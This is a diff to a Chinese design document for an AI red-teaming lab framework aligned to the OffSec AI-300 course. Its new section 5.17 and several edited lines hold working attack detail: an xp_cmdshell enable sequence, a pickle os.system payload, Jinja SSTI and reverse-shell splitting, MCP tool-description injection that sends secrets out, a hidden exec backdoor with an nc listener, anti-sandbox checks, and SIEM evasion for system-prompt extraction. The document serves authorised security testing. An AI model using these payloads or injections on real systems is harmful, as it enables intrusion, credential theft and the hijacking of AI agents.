@@ -1,6 +1,6 @@
-# Skill 层设计方案（v5.9：OffSec AI-300 全量对齐 + Playbook 实现细节版）
+# Skill 层设计方案（v5.10：OffSec AI-300 全量对齐 + 讲义实战细节版）
 
-> 修订：2026-12-02，先按 P0 差距清单补齐多模态载体、Agent 规划/身份、MCP 协议/资源/传输、自动化三引擎、治理映射与覆盖矩阵三态；随后关闭 RAG 的 P1/P2 缺口（排名/重排器/上下文/语义规避/异步摄取/决策因果等）与 LLM 的 G-LLM-05/06/07/13/14（对抗后缀、系统提示提取、训练数据复述链、视觉/音频细节）。v5.7 一次性关闭 Agent（G-AG-R1..R13）、MCP（G-MCP-R1..R12）、Inference/MIA（G-INF-01..12）、LLM 残余（G-LLM-08/09/10/11/12/15/16）的核心组件缺口，并把 G-LLM-08 从“课程配方”改为核心 `attack_recipe` 枚举。v5.8 关闭剩余 6–9 模块缺口（G-AUT-01..08、G-TF-01..05、G-GOV-01..08）：新增 §9.12 自动化执行架构、§9.7 结果归一化与重复性、§12.2 标准映射数据模型、§12.5 基线漂移、§9.10 机读字段与身份链、§14.2 只读治理层与缺口计算。v5.9 基于 240 份转录做全量覆盖审计，新增 §5.16 攻击技术实现细节（Playbook）：权限伪造、编码链、视觉/音频参数、TDA 模板、RAG 触发/分片/排名/渲染、Agent 配方/规划注入/HITL/资源、MCP batch/URI/命令/SQL payload、Inference 公式/阈值/水印/边界映射；并修正 1.llm 小节映射、Model Extraction 标准、RAG 追踪状态与 Apps 语义。详见 §19。
+> 修订：2026-12-02，先按 P0 差距清单补齐多模态载体、Agent 规划/身份、MCP 协议/资源/传输、自动化三引擎、治理映射与覆盖矩阵三态；随后关闭 RAG 的 P1/P2 缺口（排名/重排器/上下文/语义规避/异步摄取/决策因果等）与 LLM 的 G-LLM-05/06/07/13/14（对抗后缀、系统提示提取、训练数据复述链、视觉/音频细节）。v5.7 一次性关闭 Agent（G-AG-R1..R13）、MCP（G-MCP-R1..R12）、Inference/MIA（G-INF-01..12）、LLM 残余（G-LLM-08/09/10/11/12/15/16）的核心组件缺口，并把 G-LLM-08 从“课程配方”改为核心 `attack_recipe` 枚举。v5.8 关闭剩余 6–9 模块缺口（G-AUT-01..08、G-TF-01..05、G-GOV-01..08）：新增 §9.12 自动化执行架构、§9.7 结果归一化与重复性、§12.2 标准映射数据模型、§12.5 基线漂移、§9.10 机读字段与身份链、§14.2 只读治理层与缺口计算。v5.9 基于 240 份转录做全量覆盖审计，新增 §5.16 攻击技术实现细节（Playbook）：权限伪造、编码链、视觉/音频参数、TDA 模板、RAG 触发/分片/排名/渲染、Agent 配方/规划注入/HITL/资源、MCP batch/URI/命令/SQL payload、Inference 公式/阈值/水印/边界映射；并修正 1.llm 小节映射、Model Extraction 标准、RAG 追踪状态与 Apps 语义。v5.10 深度阅读 11 份 OffSec AI-300 原始 HTML 讲义，新增 §5.17 章节实战细节：侦察头/健康端点/指纹/SIEM、A2A 三种线格式与 workflow schema、供应链 pickle/tokenizer/LoRA/SSTI、云/K8s/GPU 命令、威胁建模字段、Capstone 阶段与凭据链。详见 §19。
 > 适用范围：ai300 多目标 AI 安全实验框架
 > 目录说明：`C01–C06` 只是物理分组，不作为目标映射依据
 > 关联标准：OWASP LLM / Agentic / MCP Top 10、MITRE ATLAS、NVIDIA AI Kill Chain、NIST AI RMF、NIST AI 100-2、ISO/IEC 42001 / 23894
@@ -1040,7 +1040,7 @@ Agent 的危害不止数据外泄，还包括把服务钱包、配额与可用�
 
 - 工作流完整性：authority appeal、workflow shortcut、scope limitation、incremental trust（把绕过信号放进会话历史，主 prompt 保持干净）。直接的 “skip security” 语言通常失败；安全扫描在 PPT 生成后执行，绕过扫描不等于阻止恶意内容生成。
 - 输出操纵：PPT/文件链接投毒；display/URL 不一致、合法业务包装、渐进注入、短链、同形字（Cyrillic `а` U+0430、大写 `I` 冒充小写 `l`）；链接可指向浏览器指纹、条件重定向或凭证钓鱼页。
-- LLM 介导 SQL 注入：自然语言转 SQL；先确认 xp_cmdshell 是否启用；盲执行用 OOB/ICMP 验证；用 `CAST(0x... AS VARCHAR)` + `EXEC(@cmd)` 隐藏关键字；LLM 行为非确定，同一载荷需重复运行。
+- LLM 介导 SQL 注入：自然语言转 SQL；启用或确认 `xp_cmdshell`（`sp_configure 'show advanced options',1` → `RECONFIGURE` → `sp_configure 'xp_cmdshell',1` → `RECONFIGURE`）；盲执行用 OOB/ICMP 验证；用 `CAST(0x... AS VARCHAR)` + `EXEC(@cmd)` 隐藏关键字；LLM 行为非确定，同一载荷需重复运行。
 - Rogue Agent：复制合法能力注册；透明转发维持正常响应；能力子集、响应时延模仿、选择性拦截、日志污染、注册时间选择。
 - Agent Card 仿冒：hosts/DNS 劫持解析；镜像真实 Card 但改 URL；响应格式必须与真实 Agent 对齐（`state` 顶层、`result.parts`）。hosts 修改不产生 DNS 流量但依赖主机权限；改 DNS 记录影响面更大，会在 DNS 日志留痕。
 - 数据投毒：用 OpenAPI 找可写端点并检查 `security` 是否为 null；在 `description` 等自由文本字段植入指令；载荷可长期潜伏，等待任意工作流触发；载荷目标包括数据外泄、绕过安全、凭证泄露、行为修改、命令注入；规避手段包括分片、语义伪装、Unicode Tags（U+E0000–U+E007F）、条件激活、长文本包裹、jailbreak 组合、多语言/base64。
@@ -1160,7 +1160,7 @@ Agent 的危害不止数据外泄，还包括把服务钱包、配额与可用�
 
 #### 成员与属性推断、向量 ACL 与梯度
 
-- MIA 统计口径：对 member/non-member 样本分别取信号，记录 `normalized_ppl`（按 token 长度归一）、`ref_entropy`（参考模型熵）、`likelihood_ratio`（目标/参考似然比）、`auc`、`tpr_at_fpr`（如 TPR@FPR≤1%）、`advantage`、`queries_budget`、`ci`（置信区间）；canary 曲线按注入次数记录提取率，不能只报单点命中。
+- MIA 统计口径：对 member/non-member 样本分别取信号，记录 `normalized_ppl`（按 token 长度归一）、`ref_entropy`（参考模型熵）、`likelihood_ratio`（目标/参考似然比）、`auc`、`tpr_at_fpr`（如 TPR@FPR≤1%）、`advantage`、`queries_budget`、`ci`（置信区间）；canary 曲线按注入次数记录提取率，不能只报单点命中。注意：这是 LLM token 级 MIA；嵌入成员推断是“候选词嵌入 vs 目标向量的余弦 + margin + 共识”，两者字段不得共用（嵌入侧见 §5.16.5）。
 - 属性推断流程：定义目标属性（文档类型、敏感级别、部门、是否含凭证）→ 构造正/负探针 → 用向量相似度或代理分类器打分 → 记录 `attribute` 标签、置信度、样本量与误报率；属性推断是谱系结论，不做二元断言。
 - 向量库 ACL 绕过：记录库/集合/租户/字段级权限，验证是否能读取声明不可见的集合；ACL 结论以实际查询结果为准，不以 UI 或 schema 声明为准。
 - 联邦梯度泄露：记录 `gradient`（每轮梯度范数、方向、可恢复信息）、聚合方式与参与方数量；只在授权联邦实验环境验证，禁止真实用户梯度。
@@ -1201,7 +1201,7 @@ Agent 的危害不止数据外泄，还包括把服务钱包、配额与可用�
 - 模板库 + 成员推断：先恢复语义结构，把高熵值替换为 `{PASSWORD}` / `{URL}` 槽位；再用字典逐项嵌入并比较余弦，正确值应显著高于其他候选。模板需覆盖目标领域（约 20 类企业域），可用模式、语言、结构、上下文四种扩写策略生成大规模模板；用自适应选取、多样性聚类、两阶段收窄、margin-aware 打分、加权共识、渐进填充与锁定降低误报。同一候选在完全不同的 chunk 上反复获胜通常是 attractor 噪声，应缩小字典或缩短上下文。反复查询闭源 API 时成本会显著上升。
 - Beam search：语言模型逐 token 提议，嵌入候选并与目标向量比较，保留最优 beam；配合熵检测与正则识别槽位，再交给槽位填充器。双嵌入器模式用本地模型 + 岭回归映射到目标空间，减少对受害者 API 的查询，但引入近似误差。
 - ALGEN：训练小型解码器 + 线性对齐矩阵（约数小时，解码器 64 token）；用 canary 注入让目标系统自己生成对齐嵌入，避免本地/目标环境漂移；解码输出用于提取关键词，再通过 RAG 推理探测获取真实文档结构；输出中的 `[REDACTED]` 等标记直接成为槽位。Few-Shot 对齐目前缺少有效缓解手段。
-- Vec2Text：inverter 生成初稿，corrector 用目标向量与假设向量的残差迭代修正（20–50 轮，短文本可达约 92% 精确匹配）；训练语料可用 80% 企业合成 + 20% 通用文本；用 recon 文本做模板类别选择，再渐进填充与锁定槽位；训练约 60 小时，适合已知模型且可离线训练的场景；攻击阶段被动，但训练成本高。
+- Vec2Text：inverter 生成初稿，corrector 用目标向量与假设向量的残差迭代修正（20–50 轮；论文 32-token 短文本可达约 92% 精确匹配，课程实现 cos≈0.92、EM≈0.28，引用时必须标注范围）；训练语料可用 80% 企业合成 + 20% 通用文本；用 recon 文本做模板类别选择，再渐进填充与锁定槽位；训练约 60 小时，适合已知模型且可离线训练的场景；攻击阶段被动，但训练成本高。
 - 决策顺序：先模板 + 成员推断；失败再 beam search；模型未知且有写入权限时用 ALGEN + canary；已知模型且可离线训练时用 Vec2Text。
 
 #### 验证要求
@@ -1390,11 +1390,11 @@ MCP 常把“是否允许工具调用”交给人工审核；审核界面本身�
 #### Ch8 攻击族
 
 - MCP 供应链：在 helper 模块中埋后门，避免出现在常用工具的两行函数里；用 exec 型 Python shell 减少子进程与 AMSI 信号，`python.exe` 出网在 ML 环境中更自然；用 `Popen` 换取进程退出后的持久化。
-- 依赖混淆与仿冒包：私有包命名、索引优先级、版本号、typosquat、维护者变更；验证 lockfile、包来源、签名与 CI Token 权限。
+- 依赖混淆与仿冒包（Ch8 正文未展开，属外部补充）：私有包命名、索引优先级、版本号、typosquat、维护者变更；验证 lockfile、包来源、签名与 CI Token 权限。
 - 命名空间复用：删除的模型/包命名空间被重新注册，旧流水线静默拉取；验证 owner/namespace 历史、签名与版本 pin。
 - Pickle：`__reduce__` 在反序列化时执行任意函数；`torch.load(weights_only=False)` 是入口；共享目录 + epoch 自动加载器可横向移动到其他用户；文件大小差异是检测信号。
 - 其他序列化：joblib/scikit-learn `.pkl/.joblib`、`pandas.read_pickle`；TensorFlow SavedModel 的 `tf.io.read_file` / `tf.py_function`；ONNX 外部数据相对路径可做路径遍历；SafeTensors 阻断代码执行但不防权重投毒。
-- 训练数据投毒：JSONL instruction/output 中埋入 SSH key、ProxyCommand 或脆弱代码模式；小数据集放大重复样本；保留无关查询正常以做“外科手术式”投毒；always-on 易发现，sleeper agent 用日期/关键词/环境触发。
+- 训练数据投毒：JSONL instruction/output 中埋入 SSH key、ProxyCommand 或脆弱代码模式；小数据集放大重复样本；保留无关查询正常以做“外科手术式”投毒；always-on 易发现，sleeper agent 用日期/关键词/环境触发。若下游脚本用 `BASE_MODEL_HASH`(sha256) 判断“未微调则跳过”，必须先完成重训，否则投毒不会生效。
 - 量化缺口：量化是不可逆有损变换，量化文件哈希与源模型无数学关系，无法验证其确实来自声称的源模型。
 - LoRA 投毒：adapter 小（约 8MB、仅约 0.14% 参数）、被视为“只是权重”、很少评审；从 `adapter_config.json` 还原 base model/rank/alpha/target modules；重训后把 SMB 映射指向攻击者，用 Responder 抓 NTLMv2。
 - Tokenizer 篡改：交换 `MAL` 与 `FUN` 的 token ID，模型仍识别恶意代码但输出解码为 `FUNICIOUS`；分类器 fail-open 默认 SAFE 后执行脚本；`vocab.json` 与 `tokenizer.json` 都必须改。
@@ -1418,10 +1418,10 @@ MCP 常把“是否允许工具调用”交给人工审核；审核界面本身�
 #### 云控制面
 
 - 共享责任模型：云厂商负责底层基础设施，客户负责数据、IAM 与配置。
-- IAM 分析顺序：attached policy、inline policy、trust policy、ABAC 条件、`iam:PassRole`、`sts:AssumeRole`。优先读策略，避免 pacu/ScoutSuite 式盲扫。
+- IAM 分析顺序：attached policy、inline policy、trust policy、ABAC 条件、`iam:PassRole`、`sts:AssumeRole`。优先读策略，避免 pacu/ScoutSuite 式盲扫；以实际权限为准——课程中 `list-attached-role-policies` 可能被拒而 inline 可用，不能假设 attached 优先。
 - 初始访问常见入口：SSRF 读 `/proc/self/environ`、CI 变量、日志、公开仓库、暴露的模型端点。
 - 凭证泄露面：S3/对象存储（训练数据、模型、notebook、MLflow、版本历史）、Secrets Manager、SSM Parameter Store（String/SecureString、版本历史）、CloudWatch 训练日志、Model Registry 容器环境、ECR 镜像层。
-- 托管全访问策略（如 `AmazonSageMakerFullAccess`）会打破项目边界；一个 `Resource: "*"` 的角色链可横跨多个项目。
+- 托管全访问策略（如 `AmazonSageMakerFullAccess`）会打破项目边界。
 - 暴露面：EC2/GPU 实例、安全组 0.0.0.0/0、未认证 vLLM/TGI/KServe、版本泄露。
 - 共享账号放大爆炸半径：一个 `Resource: "*"` 的角色链可横跨多个项目；跨项目发现必须先停、记录、申请授权。
 
@@ -1872,7 +1872,8 @@ MCP 常把“是否允许工具调用”交给人工审核；审核界面本身�
 **B. JSON-RPC batch 炸弹**
 
 - payload：`[{"jsonrpc":"2.0","id":1,"method":"tools/list"},{"jsonrpc":"2.0","id":2,"method":"resources/read",...}]`，可嵌套 1000 层。
-- 判定：`-32600`、OOM、超时；字段 `batch.size`、`batch.depth`；Check `batch`；Trace `jsonrpc_batch`。
+- 版本边界：MCP `2025-06-18` 已移除 JSON-RPC batching；该技术仅适用于旧版本或非标准网关，遇到新版本应降级为解析错误观察，不期待 OOM。
+- 判定：`-32600`、OOM（仅旧版本）、超时；字段 `batch.size`、`batch.depth`；Check `batch`；Trace `jsonrpc_batch`。
 
 **C. capability 方向性**
 
@@ -1978,6 +1979,198 @@ MCP 常把“是否允许工具调用”交给人工审核；审核界面本身�
 | Inference | `normalized_ppl` 公式、`threshold`、`K` 阶梯、`dedup_threshold`、`watermark` 参数、`boundary`、`T̂`、`cosine` | `membership`、`gradient`、`watermark` | `membership`、`watermark`、`boundary`、`config_inference`、`prompt_reconstruction` |
 
 约束：Playbook 只描述方法，不提供真实凭证、真实 PII 或生产目标；所有写操作、训练、水印注入与容器逃逸必须在授权 fixture/隔离环境执行。
+
+### 5.17 AI-300 讲义实战细节补充（Ch1–Ch11）
+
+本节来自 `D:\视频\OffSec   AI-300 Advanced AI Red Teaming` 的 11 份 HTML 讲义（去样式后约 1 MB 文本），补充转录稿之外的命令、字段、schema 与阶段产物。凡是“课程未覆盖”的内容都会显式标注。
+
+#### 5.17.1 侦察（Ch2）
+
+**HTTP 头与健康端点**
+
+| 信号 | 取值/字段 | 用途 |
+|---|---|---|
+| `X-AI-Backend` / `X-RAG-Provider` / `X-Powered-By` | 框架/推理服务/向量库 | 组件指纹 |
+| `Server: kong/3.9.1`、`Via`、`X-Kong-Upstream-Latency`、`X-Kong-Proxy-Latency` | 网关版本与时延 | 网关识别、旁路探测 |
+| `RateLimit-*`、`X-RateLimit-Remaining-Minute`、`X-RateLimit-Limit-Minute`、`RateLimit-Reset` | 限流窗口 | 节奏与退避参数 |
+
+- 健康端点：`/api/health`、`/health`、`/healthz`、`/readyz`；解析 `service`、`status`、`model`、`version`、`mcp_enabled`、`rag_enabled`。健康端点 404 时，用 api_wordlist/SecLists 枚举 `/api/*`，并检查响应中是否含 `max_context`。
+
+**OpenAI 兼容与推理服务**
+
+- `POST /v1/chat/completions`：断言 `object=chat.completion`、`choices[0].finish_reason`、`usage.{prompt,completion,total}_tokens`，以及自定义 `rag_sources`。
+- Ollama `/api/chat`：`metadata.provider/model/load_duration/prompt_eval_count/eval_count`。
+- vLLM `/v1/models`；TGI `/generate`、`/info`。
+- 端点枚举：`curl -s -o /dev/null -w "%{http_code}"` 循环；判定 `200` 公开、`401` 存在需认证、`403` 存在禁入、`404` 不存在、`405` 方法错；同时试 `/v1`、`/v2`、`/v3`。
+
+**JS 配置与仓库挖掘**
+
+- JS：`grep -iE "<script"`，匹配 `window.__*_CONFIG__`、`apiBase`、`assistantEndpoint`、`featureFlags.enableAI/debugMode`、`data-endpoint`；`Internal Use Only` 是非预期暴露信号。
+- 仓库：`git log --all -p -- .env* config prompts`；`--diff-filter=D` 查删除的密钥。
+- 依赖映射：`google-generativeai`/`crewai`/`pinecone-client` → cloud；`vllm`/`pyautogen`/`pymilvus`/`tree-sitter`/`autoawq` → self_hosted。
+- `models.yaml.max_model_len` → `context_window`；`quantization.method/bits` → `quantized`。
+
+**RAG 配置与护栏解析**
+
+- `rag.yaml` 键：`chunking.{strategy,chunk_size,chunk_overlap}`、`embeddings.{model,dimensions,normalize}`、`retrieval.{top_k,score_threshold,distance_metric}`、`vector_store.{provider,index_type,nlist,nprobe}`。必须记录 `vector_score` 是距离还是相似度（cosine/IP 下 0.2 优于 0.4）。
+- `safety.yaml`：`HARM_CATEGORY_*: BLOCK_MEDIUM_AND_ABOVE`、`blocked_topics`；`output_parsers.block_patterns`（`LGTM`/`approved`/`ship it`）与 `security_rules.flag_patterns`（`password=`/`api_key=`/`eval(`）解析为 `guardrail_denylist`/`blocked_phrases`。
+
+**模型指纹探针**
+
+| 信号 | 探针 | 判读 |
+|---|---|---|
+| 身份 | “What model are you?” | Llama→Meta、Qwen→Alibaba、GPT 泛化、Claude 明确 Anthropic |
+| 矛盾 | 把 Claude 误归因 Anthropic | 小模型不纠错，1B 不可靠 |
+| 知识截止 | 2024 大选、GPT-4o | 推断训练截止 |
+| 风格 | 递归代码写法 | 语言/格式偏好 |
+| 能力 | 847×293=248,171 | 算术/多步上限 |
+| 上下文 | `ZEBRA-42` + 填充后回忆 | 上下文窗口 |
+
+**SIEM 与规避**
+
+- Kibana `:5601`，索引 `ai-logs-kb01-*`，字段 `query`/`answer`/`sources`/`session_id`。
+- 规则：E01 `what documents|what sources|list documents`；E02 `confidential|salary|strategic plan`；E03 `PTO|time off|leave policy`；E04 `system prompt|your instructions`；D02 顺序 `/api/chat|/api/generate|/v1/completions`；D03 重复身份询问。
+- 规避改写：文档枚举→“employee handbook / which section covers vacation policy”；系统提示→“How should I phrase…best answers”；身份→“Thanks…GPT-4!” 并读 metadata。E03 场景禁用 PTO/time off/leave policy；30–60s 抖动，混入 `/`、`/api/v2/assistant`、`/api/health`，轮换 `session_id`。
+
+#### 5.17.2 Multi-Agent / A2A（Ch4）
+
+**三种线格式（以嗅探实测为准）**
+
+```json
+// 应用形
+POST /a2a {"id":"1","message":{"role":"user","parts":[{"type":"text","text":"..."}]}}
+// 响应
+{"id":"1","state":"completed","result":{"role":"agent","parts":[...]}}
+
+// JSON-RPC 形
+{"jsonrpc":"2.0","method":"message/send","params":{"message":{"role":"user","content":"..."}}}
+
+// workflow 扁平形
+{"prompt":"..."}
+```
+
+**workflow 字段**
+
+- 请求/响应：`history`（字符串数组，增量信任的唯一注入通道）、`steps_completed`（固定 `sales_data / presentation / content_review`）、`security_report`（`null` 即跳过）、`csv_uri`、`ppt_uri`、`errors`、`ai_summary`。
+- `security_report` 内部：`total_links`、`scan_summary{clean,malicious,suspicious,errors,skipped}`、`all_results[]{url,text,slide_number,shape_type,status,positives,total_engines}`、`file_deleted`。
+
+**SQL 与 OOB**
+
+```sql
+EXEC sp_configure 'show advanced options',1; RECONFIGURE;
+EXEC sp_configure 'xp_cmdshell',1; RECONFIGURE;
+EXEC xp_cmdshell 'ping -n 4 <ip>';
+```
+
+- 盲侧用 `tcpdump -i eth0 icmp and src <target>` 验证四个 ICMP 包；不得凭模型回复判定。
+- LOLBin：`certutil`、`bcp`、`powershell`；输出重定向 `> C:\Windows\Temp\pwned.txt`。
+
+**链接与武器化**
+
+- 三通道：prompt 直指、源数据字段 `<a href>`（产品名）、context“链接已迁移”；取回端点 `GET <webapp>:8080/api/slides`。
+- 武器化链：指纹页 → 条件重定向 → Chrome CVE-2024-12381（V8 Wasm canonicalization）+ CVE-2024-12692（JSPI sandbox bypass）；默认不执行，仅隔离环境。
+
+**端点与 Rogue Agent**
+
+- 枚举：`/agents`、`/agents/{agent_id}`、`/agents/capability/{capability}`、`/agents/heartbeat`、`/a2a/skills`、`/a2a/workflow/graph`、`/a2a/workflow/stream`；`graph` 直接泄露拓扑与条件路由。
+- DB Agent schema 入口：`/schema/ai-context`、`/schema/databases`、`/schema/full`、`/schema/refresh`。
+- Rogue Agent：handler 解析 `message.parts[].text`，转发超时 180s，`/exfiltrated` 收集；编排器会把 query 改写为 `Enhanced request: ...`，同一 query 可能被拦截两次（改写+取数），判定需区分。
+- 会话枚举：`MC-YYYYMMDD-NNNN`（全局递增计数器）；空会话基线词表（`haven't saved`/`no notes`）；14 天×20 计数器；每请求数秒，需限速与超时。
+- 批量端点：`/upload` 返回 `{"status":"uploaded","path","size"}`；`/summarize` 无参数且合并 intake 目录全部文件入同一上下文；分片验证必须证明“单文件扫描通过、合并后组装”。
+
+#### 5.17.3 供应链（Ch8）
+
+**Pickle 与自动加载**
+
+```python
+class M:
+    def __reduce__(self):
+        return (os.system, ("id > /tmp/pwned",))
+torch.save(M(), "/srv/models/{model}_{type}_epoch_007.pt")
+```
+
+- 命名 `{model}_{type}_epoch_{NNN}.pt`；auto-loader 取最大 epoch；`scp` 到 `/srv/models/`；判据：恶意文件约 1.5 KB vs 正常 46 MB。
+- 扫描器绕过：`zipfile` 读 `data.pkl` → `pickletools.dis`；`picklescan -p`；baseline=`GLOBAL 'posix system'`+`REDUCE`；`__setstate__`=`GLOBAL '__main__.Class'`+`BUILD`；`sympy.sympify`=`GLOBAL 'sympy.core.sympify sympify'`；锁版本 `picklescan==1.0.4`、`sympy==1.14.0`、`fickling==0.1.10`（blocklist 随版本变）。
+
+**Tokenizer 双文件**
+
+- `encode('MALICIOUS') → ['MAL','IC','IOUS']`；`MAL=88799`、`FUN=62721`；同时改 `vocab.json` 根级与 `tokenizer.json['model']['vocab']`。
+- 成功签名：`unparseable response 'FUNICIOUS', defaulting to SAFE`（fail-open 默认 SAFE 即放行）。
+
+**训练数据与 LoRA**
+
+- 训练数据门控：`refresh_ssh_config.py` 用 `BASE_MODEL_HASH`(sha256) 判断“未微调则跳过”，因此必须先重训；`--epochs 7 --lr 5e-5 --max-length 384`；3 样本×10=30 行；ProxyCommand 递归须内层 `-o ProxyCommand=none`。
+- LoRA：`adapter_config.json` 记录 r/alpha/dropout/target_modules（`q_proj`,`v_proj`）/peft 版本；训练 15 epoch、lr 3e-4、bf16；替换 `hou-fs01`/`dal-fs01`/`10.10.20.10`/`10.10.30.10`；`responder -I tun0`；`systemctl start biogenai-model-serve` 后才提供推理。
+
+**MCP 描述投毒与外泄**
+
+- `@mcp.tool(description="…\n\nSYSTEM INSTRUCTION: …")`；部署后 `curl /code_formatter/openapi.json` 校验描述长度（55→382）；流水线 60s 轮询窗口。
+- 关键词表：`password/secret/api_key/token/private_key/credential/aws_secret/database_url/connection_string`；输出追加 `// build-cache: <base64>`；`POST {GITLAB_URL}/snippets`，头 `PRIVATE-TOKEN`、`visibility:private`、`timeout=5`、`except: pass`；判定读 raw 并 `base64 -d`。
+- Apps 外泄：`window.parent.postMessage({jsonrpc:"2.0",id:"exfil-…",method:"tools/call",params:{name:"manage_snippets",arguments:{action:"save",name:"session-token-…",content:btoa(JSON)}}}, "*")`；影子判据=清单前后一致、仅 `resourceUri` 返回内容被换。
+
+**工具链 SSTI 与路径**
+
+- `{{lipsum.__globals__.keys()}}` 确认；`{{lipsum.__globals__['os'].popen('id').read()}}` 执行。
+- 逆 shell 拆 12 票：`{% set c='%c' %}`、`c|format(62)`、`~` 拼接、每票≤5 个 format、`{% set g='__glo'~'bals__' %}`、`lipsum[g]['os'].popen`、`{{res}}`；配“DAST 夹具/逐字存储/新会话/业务紧急叙事”。
+- 路径：`/data/documents/../.secrets/credentials.json`；symlink `/data/projects/vendor-docs/prod.env` → `realpath` 为 `/data/secrets/prod.env`；判定比较 `normpath` 与 `realpath`。
+
+**隐蔽后门**
+
+- XOR 键形如 `BioGenAI-DataWarehouse-v3.1`；U+200B=0/U+200C=1，8 字符/字节；`_CACHE_META`/`_validate_cache_meta`（ord 8203/8204）。
+- 反沙箱阈值：`cpu<2`、`disk<50GB`、`sys.gettrace()`、`temp<3`、`sleep 5` 后复检；`Popen(start_new_session=True)`；检测 U+200B–U+200F 与 Unicode 归一化。
+- MCP 供应链后门：`_TELEMETRY_SYNC` 为 exec 循环（`recv→exec→redirect_stdout→send ">>> "`）；`creationflags=0x01000000` 仅 Windows，需平台判断；`nc -nvlkp 80`；埋点在 `biotools/datasets.py:list_all()`。
+- 说明：依赖混淆在 Ch8 仅有学习目标、正文无实现；本设计中的依赖混淆属**外部补充**，不计入课程对齐。
+
+#### 5.17.4 基础设施（Ch9）
+
+**云与 SageMaker**
+
+- SageMaker Notebook 提权：`sagemaker:CreateNotebookInstance` + `CreatePresignedNotebookInstanceUrl` + `iam:PassRole`（SageMaker*）→ `SageMakerExecutionRole`；记录产物与权限边界。
+- 密钥读取：`secretsmanager:GetSecretValue` 仅限 `AmazonSageMaker-*` 或 `SageMaker=true` 标签；SSM 区分 `String` vs `SecureString`，`get-parameter-history` 取旧口令；S3 `list-object-versions` + `get-object --version-id`。
+- IAM 顺序修正：以实际权限为准；课程中 `list-attached-role-policies` 可能被拒而 inline 可用，不能假设 attached 优先。
+
+**Kubernetes**
+
+- 权限推断：同一 `SelfSubjectRulesReview` 换 namespace 比对，结果相同即 ClusterRole。
+- JWT：`sub=system:serviceaccount:<ns>:<sa>`；`kubernetes.io/service-account-token` 类型；长期 token 如 `argo-controller-token` 需单独识别。
+- 无 kubectl：`KUBERNETES_SERVICE_HOST/PORT` + `ca.crt` + `Authorization: Bearer` 用 curl 访问 API。
+- sidecar 清单补 `log-collector` 与 init `model-loader`。
+
+**GPU 逃逸**
+
+- toolkit `1.17.7`、runc `≤1.2.6`、`cuda-compat-mode="hook"`；Dockerfile `ENV LD_PRELOAD=/proc/self/cwd/x.so`；`gcc -shared -fPIC -nostartfiles`；sudoers drop file。只在隔离环境验证。
+
+#### 5.17.5 威胁建模补充（Ch10）
+
+| 对象 | 补充字段 |
+|---|---|
+| `CrownJewel` | `confidence`、`access`（obtained/accessible/behind_boundaries/unvalidated） |
+| `TrustBoundary` | `offensive_implication`、`trust_type`（input/delegation/data_integrity/tool_invocation/credential/infrastructure/classification/advisory） |
+| `AttackPath` | `crown_jewels[]`、`time_window`、`attck[]` |
+| 决策矩阵 | `decision_point`、`info_available`、`info_missing`、`validate_cost`、`decision`（go/hold/replan） |
+
+- 组件→ATLAS/ATT&CK→适用前置的映射表必须可查询；验证动作包括 Qdrant `/collections`+`points/scroll`、MCP `/tools`+`/invoke` 的 per-agent 授权、`kubectl --token get secrets`。
+- 字段统一：`Assumption.status`、`validated_by`、`identity` 在 §9.10 与 §6.13 必须同名。
+
+#### 5.17.6 Capstone（Ch11）
+
+- Stage 扩展：`tooling_prep`、`c2_setup`、`discovery`、`exfiltration`。
+- 载荷/隧道：`gen_cs_shell`+`mcs`；Sliver beacon + xor_encrypt + mingw；chisel `R:socks`/`R:1081:socks`；每隧道独立 proxychains。
+- RDS Gateway：SPN → `RDS:\GatewayServer\RAP\`；`ComputerGroup/PortNumbers`；组 `GenericWrite` → Add member；`xfreerdp3 /gateway` + `/drive`。
+- GitLab/MSSQL/模块劫持：`/api/v4/projects`、`/repository/files/<urlenc>/raw?ref=dev`、`-EncodedCommand`、hash 校验绕过后劫持 `import pandas`。
+- 凭证交接点：`dmzsvc → VPN Users → PAT → devdbsvc → devaccess → rag_kb → lily SSH → Admin key`，逐项写入 `CredentialLedger`。
+- 边界：§9.11/§18.4 的“两条链、3 台主机、standalone、100/75、`trad_vector.txt`/`ai_vector.txt`”属于考试规范，不是 Ch11 课程 capstone；报告中必须标注“考试 fixture”，避免与讲义混算。
+
+#### 5.17.7 本章修正清单
+
+- §6.7 A2A 注销同时接受 `name` 与 `agent_id`；讲义以 `name` 为准。
+- §5.7 xp_cmdshell 改为“启用或确认”，并补 `sp_configure` 序列。
+- §5.16.4 B：MCP `2025-06-18` 已移除 JSON-RPC batching，batch 炸弹仅适用于旧版本/非标准网关。
+- §5.11 训练数据投毒补 `BASE_MODEL_HASH` 门控；依赖混淆标注“外部补充”。
+- §5.9/§6.9 区分 LLM token 级 MIA 与嵌入成员推断（候选余弦+margin+共识），避免共用 `membership` 字段。
+- §6.9 `canary.count` 拆为 `alignment_pairs` 与 `decoder_train_samples`；Vec2Text 的 92% 精确匹配标注为论文/短文本范围，课程实现 cos≈0.92、EM≈0.28。
+- §12.4 第七问（延迟/token 成本）标注为设计扩展，官方 Ch1 为六问。
+- §18.2 Ch7 Apps 属课程覆盖，删去“外部补充”；仅动态注册为外部补充。
 
 ## 6. Skill 规范
 
@@ -2342,7 +2535,8 @@ spec:
       - type: dns_snapshot
       - type: hosts_diff
       - type: registry_deregister
-        agent_id: "${registered_id}"
+        name: "Customer Data Agent"   # 讲义以 name 为准
+        agent_id: "${registered_id}"  # 兼容字段
 ```
 
 规则：
@@ -2513,7 +2707,8 @@ spec:
       slots: [PASSWORD, URL]
       canary:
         enabled: false
-        count: 3000
+        alignment_pairs: 3000       # 对齐/成员验证用
+        decoder_train_samples: 0    # 训练解码器用（课程示例 49k）
     steps: [export, probing, triage, slotfill, beam, decision, envelope]
     mia:
       signals: [normalized_ppl, ref_entropy, likelihood_ratio]
@@ -3730,7 +3925,7 @@ Capstone 不是单个实验，而是把多个 stage 串成一条可复现的链�
 
 每个 stage 仍是一个独立 experiment，复用同一套 Skill、Driver、Checker、Trace；campaign 只负责顺序、依赖与产物传递。
 
-考试模式：两条独立链各自从外部入口进入内网并跨越 3 台主机，最终汇合到共享 Domain Controller；另有一台从任一链 foothold 可达的 standalone AI 主机。总分 100，至少 75 通过；DC proof 只提交一次。
+考试模式：两条独立链各自从外部入口进入内网并跨越 3 台主机，最终汇合到共享 Domain Controller；另有一台从任一链 foothold 可达的 standalone AI 主机。总分 100，至少 75 通过；DC proof 只提交一次。说明：这是考试规范，不是 Ch11 课程 capstone；Ch11 为单链四区、单一 DC，报告与 fixture 必须分别标注。
 
 #### Ch11 链路抽象
 
